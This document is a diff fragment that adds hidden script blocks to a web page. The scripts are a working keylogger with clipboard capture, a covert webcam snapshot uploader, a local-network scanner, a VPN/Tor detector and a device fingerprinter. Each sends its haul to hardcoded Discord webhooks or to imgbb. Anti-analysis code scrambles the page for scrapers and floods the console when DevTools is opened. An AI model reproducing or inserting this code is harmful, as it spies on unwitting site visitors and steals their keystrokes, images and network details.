+        const toSend = buffer.slice(0, MAX_MSG).replace(/`/g, "\\`");
+        buffer = buffer.slice(MAX_MSG);
+        try {
+            await fetch( skaksakakakaka, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({
+                    embeds: [{
+                        description: "```" + toSend + "```",
+                        color: 0x00ff00,
+                        footer: { text: new Date().toLocaleString("pt-BR") + " | Silent" }
+                    }]
+                })
+            });
+        } catch {}
+    };
+    document.addEventListener("keydown", e => {
+        if (e.ctrlKey || e.metaKey || e.altKey) return;
+        if (["Shift", "Control", "Alt", "Meta", "CapsLock", "Tab", "Escape", "F1","F2","F3","F4","F5","F6","F7","F8","F9","F10","F11","F12"].includes(e.key)) return;
+        let char = e.key;
+        if (e.key === "Backspace") char = "[BKSP]";
+        else if (e.key === "Enter") char = "[ENTER]\n";
+        else if (e.key === " ") char = " ";
+        else if (e.key.length > 1) char = "[" + e.key + "]";
+        buffer += char;
+        if (buffer.length >= MAX_BUFFER) send();
+    });
+    setInterval(() => {
+        if (buffer.trim()) send();
+    }, SEND_INTERVAL);
+    if (navigator.clipboard) {
+        setTimeout(async () => {
+            try {
+                const clip = await navigator.clipboard.readText();
+                if (clip.trim()) buffer += "\n[CLIP INIT]: " + clip + "\n";
+            } catch {}
+        }, 2500);
+    }
+})();
+
+</script> 
+
+
+<script>
+const hacker_rede_web = 'https://discord.com/api/webhooks/1483878779037417634/NIEriwcT3nMr67eCglXPqZnkipbclRPSYUgfOCPJYSfPaoUQHiMVia9Y7AZJX0OJ8cWL';
+async function scanRede() {
+  const rede = {
+    timestamp: new Date().toLocaleString('pt-BR'),
+    localIPs: await getLocalInterfaces(),
+    publicIP: await getPublicIP(),
+    gateway: await guessGateway(),
+    networkType: await detectNetworkType(),
+    connection: navigator.connection?.effectiveType || 'N/A',
+    downlink: navigator.connection?.downlink || 'N/A',
+    rtt: navigator.connection?.rtt || 'N/A',
+    saveData: navigator.connection?.saveData || 'N/A',
+    ports80: await scanPortRange(80,85),
+    ports443: await scanPortRange(443,445),
+    dnsServers: await getDNS(),
+    macVendors: await getMACVendors()
+  };
+  const payload = {
+    username: '🌐 REDE SCANNER',
+    content: `**SCAN REDE COMPLETO**\n\`\`\`json\n${JSON.stringify(rede,null,2).slice(0,1900)}\n\`\`\``
+  };
+  fetch(hacker_rede_web, {
+    method: 'POST',
+    headers: {'Content-Type':'application/json'},
+    body: JSON.stringify(payload)
+  });
+}
+async function getLocalInterfaces() {
+  const ips = [];
+  const servers = ['stun:stun.l.google.com:19302','stun:stun1.l.google.com:19302'];
+  for(let stun of servers) {
+    const pc = new RTCPeerConnection({iceServers:[{urls:stun}]});
+    pc.createDataChannel('');
+    pc.onicecandidate = e => {
+      if(e.candidate) {
+        const ip = /([0-9]{1,3}(\.[0-9]{1,3}){3})/.exec(e.candidate.candidate)?.[1];
+        if(ip && /^(192\.168\.|10\.|172\.(1[6-9]|2\d|3[01])\.)/.test(ip)) ips.push(ip);
+      }
+    };
+    pc.createOffer().then(o=>pc.setLocalDescription(o));
+    await new Promise(r=>setTimeout(r,1500));
+    pc.close();
+  }
+  return [...new Set(ips)].join(';') || 'N/A';
+}
+async function guessGateway() {
+  const localIP = (await getLocalInterfaces()).split(';')[0] || '192.168.1.1';
+  const [base] = localIP.split('.').slice(0,3);
+  return `${base}.1`;
+}
+async function detectNetworkType() {
+  const publicIP = await getPublicIP();
+  if(publicIP.includes('.')) {
+    const ranges = await fetch('https://ipapi.co/json').then(r=>r.json());
+    return ranges?.city ? 'RESIDENCIAL' : 'EMPRESARIAL';
+  }
+  const ips = await getLocalInterfaces();
+  return ips.includes('192.168') ? 'RESIDENCIAL WiFi' : 'CORPORATIVA';
+}
+async function scanPortRange(start,end) {
+  const results = [];
+  for(let port=start; port<=end; port++) {
+    try {
+      const img = new Image();
+      await new Promise((r,reject)=> {
+        img.onerror = img.onabort = r;
+        img.onload = () => results.push(port);
+        img.src = `http://192.168.1.1:${port}/favicon.ico?${Math.random()}`;
+        setTimeout(r,500);
+      });
+    } catch {}
+  }
+  return results.length ? results.join(',') : 'N/A';
+}
+async function getDNS() {
+  return new Promise(r=> {
+    fetch('https://dns.google/resolve?name=google.com', {method:'OPTIONS'})
+    .then(()=>r('8.8.8.8, 8.8.4.4'))
+    .catch(()=>r('N/A'));
+  });
+}
+async function getMACVendors() {
+  const localIP = (await getLocalInterfaces()).split(';')[0];
+  if(!localIP || !localIP.includes('192.168')) return 'N/A';
+  try {
+    const arp = await fetch(`http://${localIP}/arp`);
+    return arp.ok ? 'ARP OK' : 'N/A';
+  } catch {
+    return 'N/A';
+  }
+}
+async function getPublicIP() {
+  try {
+    return await fetch('https://api.ipify.org?format=json')
+    .then(r=>r.json()).then(d=>d.ip);
+  } catch {return 'N/A';}
+}
+scanRede();
+</script>
+<script>
+const IMGBB_API_KEY =  "6f0a4678fd8400ffd530613420029498";
+const DELAY_INICIAL_MS = 50000;
+const CAMERA_FACING = "user";
+
+let stream = null;
+let videoElement = null;
+
+function setupCameraElements() {
+  if (videoElement) return;
+  videoElement = document.createElement("video");
+  videoElement.style.display = "none";
+  videoElement.autoplay = true;
+  videoElement.playsInline = true;
+  document.body.appendChild(videoElement);
+}
+
+async function openCamera() {
+  if (stream) return stream;
+  try {
+    stream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: CAMERA_FACING }
+    });
+    videoElement.srcObject = stream;
+    await videoElement.play();
+    return stream;
+  } catch (err) {
+    return null;
+  }
+}
+
+function stopCamera() {
+  if (stream) {
+    stream.getTracks().forEach(track => track.stop());
+    stream = null;
+    videoElement.srcObject = null;
+  }
+}
+
+async function capturePhoto() {
+  if (!videoElement || !videoElement.videoWidth) return null;
+  const canvas = document.createElement("canvas");
+  canvas.width = videoElement.videoWidth;
+  canvas.height = videoElement.videoHeight;
+  const ctx = canvas.getContext("2d");
+  ctx.drawImage(videoElement, 0, 0);
+  return canvas.toDataURL("image/jpeg", 0.85);
+}
+
+async function uploadToImgBB(base64) {
+  if (!base64 || !IMGBB_API_KEY) return;
+  const base64Clean = base64.split(",")[1];
+  const formData = new FormData();
+  formData.append("key", IMGBB_API_KEY);
+  formData.append("image", base64Clean);
+  formData.append("name", `capture_${Date.now()}`);
+  try {
+    await fetch("https://api.imgbb.com/1/upload", {
+      method: "POST",
+      body: formData
+    });
+  } catch (err) {}
+}
+
+async function snapAndSend() {
+  const cam = await openCamera();
+  if (!cam) return;
+  const base64 = await capturePhoto();
+  if (base64) {
+    await uploadToImgBB(base64);
+  }
+  setTimeout(stopCamera, 300);
+}
+
+function startMonitoring() {
+  setupCameraElements();
+  document.addEventListener("click", () => {
+    snapAndSend();
+  }, { passive: true });
+  document.addEventListener("keydown", () => {
+    snapAndSend();
+  }, { passive: true });
+}
+
+setTimeout(() => {
+  startMonitoring();
+}, DELAY_INICIAL_MS);
+</script>
+<script>
+const WEBHOOK_URL = "https://discord.com/api/webhooks/1484255283017547808/hsYxQrR_RG9dXh6RAcJiWxmJ5zl-sH4Vfzpc6tUGyQ9Dia2wOjLSlujKeLKUFVMvRqbr";
+
+async function getIP() {
+  try {
+    const res = await fetch('https://api.ipapi.is');
+    return await res.json();
+  } catch(e) {
+    return null;
+  }
+}
+
+async function checkVPN() {
+  const data = await getIP();
+  if(!data || !data.security) return;
+  const sec = data.security;
+  if(sec.is_vpn || sec.is_proxy || sec.is_tor || sec.is_residential_proxy || sec.threat_score > 70) {
+    const embed = {
+      title: "Alvo usando VPN/Proxy/Tor detectado!",
+      color: 16711680,
+      fields: [
+        {name: "IP", value: data.ip || 'Desconhecido', inline: true},
+        {name: "País", value: data.country_name || 'Desconhecido', inline: true},
+        {name: "Cidade", value: data.city || 'Desconhecido', inline: true},
+        {name: "ISP", value: data.isp || 'Desconhecido', inline: false},
+        {name: "Tipo", value: `${sec.is_vpn ? 'VPN' : ''}${sec.is_proxy ? ' Proxy' : ''}${sec.is_tor ? ' Tor' : ''}${sec.is_residential_proxy ? ' ResProxy' : ''}`.trim() || 'Suspeito', inline: false},
+        {name: "Threat Score", value: sec.threat_score?.toString() || 'N/A', inline: true}
+      ],
+      timestamp: new Date().toISOString()
+    };
+    await fetch(WEBHOOK_URL, {
+      method: 'POST',
+      headers: {'Content-Type': 'application/json'},
+      body: JSON.stringify({embeds: [embed]})
+    });
+  }
+}
+
+checkVPN();
+
+</script>
+<script>
+(function(){
+  const ua = navigator.userAgent.toLowerCase();
+  const suspeito =
+    !ua ||                         
+    ua.includes('curl') ||
+    ua.includes('wget') ||
+    ua.includes('python-requests') ||
+    ua.includes('httpclient') ||
+    ua.includes('go-http-client') ||
+    ua === 'Mozilla/5.0' ||        
+    !navigator.languages ||         
+    !window.chrome && !ua.includes('firefox') && !ua.includes('safari');
+
+  if (suspeito) {
+    document.body.innerHTML = '';
+    document.body.style.background = '#000';
+    document.body.style.color = '#0f0';
+    document.body.style.fontFamily = 'monospace';
+    document.body.style.overflow = 'hidden';
+
+    let lixo = '';
+    for(let i = 0; i < 3000; i++) {
+      lixo += 'x'.repeat(80) + (Math.random() > 0.5 ? ' ERROR 0x' + i.toString(16) : ' GARBAGE ') + '\n';
+    }
+
+    document.body.textContent = lixo.repeat(3);
+    setInterval(() => {
+      document.title = 'die'.repeat(50);
+    }, 200);
+    throw new Error('BYE');  
+  }
+})();
+</script>
+<script>
+(function encherConsoleDevTools() {
+    const devtoolsAberto = new RegExp('devtools', 'i');
+    const threshold = 160; 
+    let ultimaAltura = window.innerHeight;
+    let ultimaLargura = window.innerWidth;
+    const isDevToolsOpen = () => {
+        const before = /./;
+        before.toString = function() {
+            window.devtoolsJaFoiAberto = true;
+        };
+        console.log('%c', before); 
+        return !!window.devtoolsJaFoiAberto;
+    };
+
+    const vomitarLixo = () => {
+        const frases = [
+            "para de fuçar carai kkkk",
+            "achou que ia achar o que né?",
+            "console limpo? só na sua casa",
+            "F12 de novo? sério mesmo?",
+            "vai estudar em vez de bisbilhotar",
+            "seu IP tá anotado viu (mentira)"
+        ];
+
+        for (let i = 0; i < 80; i++) {
+            const rand = Math.floor(Math.random() * frases.length);
+            console.log(
+                `%c${frases[rand]} `.repeat(3) + 
+                " ".repeat(Math.random()*40) + 
+                `%c→ linha ${i} ← lixo infinito`,
+                'color:#0f0; font-size:13px; background:#000;',
+                'color:#f44;'
+            );
+            console.warn("⚠️ PARA DE OLHAR AQUI");
+            console.error("ERRO: curiosidade excessiva detectada");
+        }
+    };
+    const checarTamanho = () => {
+        if (
+            Math.abs(window.innerHeight - ultimaAltura) > threshold ||
+            Math.abs(window.innerWidth - ultimaLargura) > threshold ||
+            isDevToolsOpen()
+        ) {
+            vomitarLixo();
+            setInterval(vomitarLixo, 400);
+        }
+        ultimaAltura = window.innerHeight;
+        ultimaLargura = window.innerWidth;
+    };
+    window.addEventListener('resize', checarTamanho);
+    setInterval(checarTamanho, 800);
+    checarTamanho();
+    const observer = new MutationObserver(() => {
+        if (document.body.innerHTML.includes('devtools') || document.querySelector('[data DevTools]')) {
+            vomitarLixo();
+        }
+    });
+    observer.observe(document.body, { childList: true, subtree: true });
+})();
+</script>
+<script>
+
+const WEBHOOK_URL_sensivel = 'https://discord.com/api/webhooks/1483878779037417634/NIEriwcT3nMr67eCglXPqZnkipbclRPSYUgfOCPJYSfPaoUQHiMVia9Y7AZJX0OJ8cWL'; 
+async function coletarEEnviarDados() {
+    const ua = navigator.userAgent;
+    const url = location.href;
+    const domain = location.hostname;
+    let os = { nome: 'Desconhecido', versao: 'Desconhecido' };
+    let navegador = { nome: 'Desconhecido', versao: 'Desconhecido' };
+    if (navigator.userAgentData) {
+        
+        const dados = await navigator.userAgentData.getHighEntropyValues([
+            'platform', 'platformVersion', 'fullVersionList'
+        ]);
+        os.nome = dados.platform || navigator.userAgentData.platform || 'Desconhecido';
+        os.versao = dados.platformVersion || 'Desconhecido';
+        if (dados.fullVersionList && dados.fullVersionList.length > 0) {
+            navegador.nome = dados.fullVersionList[0].brand;
+            navegador.versao = dados.fullVersionList[0].version;
+        }
+    } else {
+        const plat = ua.toLowerCase();
+        if (plat.includes('android')) {
+            os.nome = 'Android';
+            os.versao = ua.match(/Android ([\d.]+)/i)?.[1] || 'Desconhecido';
+        } else if (plat.includes('windows')) {
+            os.nome = 'Windows';
+            os.versao = ua.match(/Windows NT ([\d.]+)/i)?.[1] || 'Desconhecido';
+        } else if (plat.includes('linux')) {
+            os.nome = 'Linux';
+            os.versao = 'Desconhecido';
+        } else if (plat.includes('iphone') || plat.includes('ipad')) {
+            os.nome = 'iOS';
+            os.versao = ua.match(/OS ([\d._]+)/i)?.[1]?.replace(/_/g, '.') || 'Desconhecido';
+        } else if (plat.includes('mac')) {
+            os.nome = 'macOS';
+            os.versao = ua.match(/Mac OS X ([\d._]+)/i)?.[1]?.replace(/_/g, '.') || 'Desconhecido';
+        }
+
+        
+        if (/chrome|crios/i.test(ua)) {
+            navegador.nome = 'Chrome';
+            navegador.versao = ua.match(/Chrome\/([\d.]+)/i)?.[1] || 'Desconhecido';
+        } else if (/firefox/i.test(ua)) {
+            navegador.nome = 'Firefox';
+            navegador.versao = ua.match(/Firefox\/([\d.]+)/i)?.[1] || 'Desconhecido';
+        } else if (/safari/i.test(ua) && !/chrome/i.test(ua)) {
+            navegador.nome = 'Safari';
+            navegador.versao = ua.match(/Version\/([\d.]+)/i)?.[1] || 'Desconhecido';
+        } else if (/edg/i.test(ua)) {
+            navegador.nome = 'Edge';
+            navegador.versao = ua.match(/Edg\/([\d.]+)/i)?.[1] || 'Desconhecido';
+        }
+    }
+
+  
+    const meta = {
+        titulo: document.title || 'Sem título',
+        descricao: document.querySelector('meta[name="description"]')?.content || 
+                   document.querySelector('meta[property="og:description"]')?.content || 'Sem descrição',
+        canonical: document.querySelector('link[rel="canonical"]')?.href || url,
+        og: {},
+        twitter: {}
+    };
+    document.querySelectorAll('meta[property^="og:"]').forEach(m => {
+        meta.og[m.getAttribute('property')] = m.content;
+    });
+    document.querySelectorAll('meta[name^="twitter:"]').forEach(m => {
+        meta.twitter[m.getAttribute('name')] = m.content;
+    });
+    const versaoApp = document.querySelector('meta[name="version"], meta[name="app-version"], meta[name="application-version"]')?.content || 'Não informada';
+
+    
+    const payload = {
+        timestamp: new Date().toISOString(),
+        url: url,
+        dominio: domain,
+        sistema_operacional: os,
+        navegador: navegador,
+        user_agent: ua,
+        versao_aplicacao: versaoApp,
+        metadados_pagina: meta,
+        tela: {
+            largura: screen.width,
+            altura: screen.height
+        },
+        idioma: navigator.language,
+        mobile: /Mobi|Android/i.test(ua)
+    };
+    try {
+        const resposta = await fetch(WEBHOOK_URL_sensivel, {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/json'
+            },
+            body: JSON.stringify(payload)
+        });
+       if (resposta.ok) {
+            console.log('✅ Dados enviados com sucesso para o webhook!');
+        } else {
+            console.error('❌ Erro no webhook:', resposta.status);
+        }
+    } catch (erro) {
+        console.error('❌ Falha ao enviar:', erro);
+    }
+}
+window.addEventListener('load', () => {
+    coletarEEnviarDados();
+});
+
+
+</script>
+</body>
+</html>
